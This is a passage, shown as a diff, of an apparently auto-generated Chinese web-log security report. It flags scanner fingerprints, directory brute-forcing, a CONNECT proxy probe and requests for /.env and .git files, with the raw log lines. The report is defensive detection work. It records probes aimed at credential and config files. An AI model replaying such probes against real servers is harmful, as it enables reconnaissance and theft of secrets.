+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.58</span>
+    <span class="time">2026-12-10 04:47:35</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env</div>
+  <pre class="raw">198.51.100.58 - - [10/Dec/2026:04:47:35 +0800] &quot;GET /.env HTTP/1.1&quot; 200 827 &quot;-&quot; &quot;Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.129 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.242</span>
+    <span class="time">2026-12-10 04:42:21</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">198.51.100.242 - - [10/Dec/2026:04:42:21 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">协议误用探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.53</span>
+    <span class="time">2026-12-10 04:36:34</span>
+  </div>
+  <div class="reason">300 秒内 3 次；状态码 [400]；首行请求：CONNECT httpbin.org:443 HTTP/1.1；UA：-</div>
+  <pre class="raw">203.0.113.53 - - [10/Dec/2026:04:36:34 +0800] &quot;CONNECT httpbin.org:443 HTTP/1.1&quot; 400 150 &quot;-&quot; &quot;-&quot; &quot;rt=0.219&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">慢速目录探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.13</span>
+    <span class="time">2026-12-10 04:11:56</span>
+  </div>
+  <div class="reason">30 分钟内 15 次 4xx（401×0 / 403×1 / 404×14），涉及 15 个不同路径，符合被拦截后的慢速路径探测</div>
+  <pre class="raw">203.0.113.13 - - [10/Dec/2026:04:11:56 +0800] &quot;GET /.git/index HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; rv:78.0) Gecko/20100101 Firefox/78.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.13</span>
+    <span class="time">2026-12-10 04:11:56</span>
+  </div>
+  <div class="reason">60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征</div>
+  <pre class="raw">203.0.113.13 - - [10/Dec/2026:04:11:56 +0800] &quot;GET /.gitignore HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; rv:78.0) Gecko/20100101 Firefox/78.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">慢速目录探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.249</span>
+    <span class="time">2026-12-10 01:55:04</span>
+  </div>
+  <div class="reason">30 分钟内 15 次 4xx（401×0 / 403×1 / 404×14），涉及 15 个不同路径，符合被拦截后的慢速路径探测</div>
+  <pre class="raw">192.0.2.249 - - [10/Dec/2026:01:55:04 +0800] &quot;GET /.git/hooks/update.sample HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; rv:78.0) Gecko/20100101 Firefox/78.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.249</span>
+    <span class="time">2026-12-10 01:55:04</span>
+  </div>
+  <div class="reason">60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征</div>
+  <pre class="raw">192.0.2.249 - - [10/Dec/2026:01:55:04 +0800] &quot;GET /.git/hooks/pre-push.sample HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; rv:78.0) Gecko/20100101 Firefox/78.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.40</span>
+    <span class="time">2026-12-10 01:15:45</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env</div>
+  <pre class="raw">203.0.113.40 - - [10/Dec/2026:01:15:45 +0800] &quot;GET /.env HTTP/1.1&quot; 200 827 &quot;-&quot; &quot;Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.129 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.212</span>
+    <span class="time">2026-12-10 00:25:15</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）</div>
+  <pre class="raw">198.51.100.212 - - [10/Dec/2026:00:25:15 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.223</span>
+    <span class="time">2026-12-10 00:16:35</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">203.0.113.223 - - [10/Dec/2026:00:16:35 +0800] &quot;GET /manager/html HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div>
+<h2>四、备注</h2><ul><li>文本按 utf-8 解码。</li><li>AI 研判已关闭，仅输出规则检测结果。</li></ul>
+</body></html>
